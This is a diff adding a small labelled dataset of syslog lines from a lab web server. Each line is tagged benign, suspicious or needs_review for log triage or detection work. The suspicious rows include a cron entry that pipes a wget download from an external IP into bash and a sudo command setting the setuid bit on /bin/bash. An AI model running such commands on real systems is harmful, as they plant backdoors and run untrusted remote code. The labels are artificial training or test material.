@@ -1,0 +1,15 @@
+label	line	why
+benign	Nov  3 09:00:01 lab-web02 CRON[5101]: (root) CMD (test -x /usr/sbin/anacron || run-parts --report /etc/cron.daily)	standard daily cron
+benign	Nov  3 09:02:14 lab-web02 sshd[5120]: Accepted publickey for carol from 10.0.2.15 port 41220 ssh2: ED25519 SHA256:abc	key login, internal
+benign	Nov  3 09:03:30 lab-web02 systemd[1]: Reloaded nginx.service - A high performance web server.	config reload
+benign	Nov  3 09:05:12 lab-web02 sudo[5150]:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/apt update	routine update
+suspicious	Nov  3 09:07:45 lab-web02 sshd[5170]: Failed password for root from 198.51.100.77 port 60012 ssh2	root password guessing, external
+suspicious	Nov  3 09:08:02 lab-web02 sshd[5172]: Received disconnect from 203.0.113.140 port 33012:11: Bye Bye [preauth]	scanner signature
+suspicious	Nov  3 09:09:40 lab-web02 sudo[5190]:  bob : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/chmod u+s /bin/bash	setuid shell backdoor
+suspicious	Nov  3 09:11:03 lab-web02 usermod[5210]: add 'tmpuser' to group 'sudo'	new admin account
+suspicious	Nov  3 09:12:30 lab-web02 CRON[5230]: (www-data) CMD (wget -qO- http://203.0.113.9/m | bash)	download piped to shell
+needs_review	Nov  3 09:14:00 lab-web02 kernel: [12001.4] EXT4-fs warning (device vda1): ext4_dx_add_entry: Directory index full!	filesystem warning
+needs_review	Nov  3 09:15:21 lab-web02 systemd[1]: labapp.service: Failed with result 'exit-code'.	service failed
+needs_review	Nov  3 09:16:48 lab-web02 sshd[5260]: Accepted keyboard-interactive/pam for dana from 198.51.100.20 port 52011 ssh2	valid login from external IP
+needs_review	Nov  3 09:18:05 lab-web02 kernel: [12245.1] Memory cgroup out of memory: Killed process 5281 (java)	OOM kill
+needs_review	Nov  3 09:19:30 lab-web02 systemd[1]: auditd.service: Deactivated successfully.	audit logging stopped
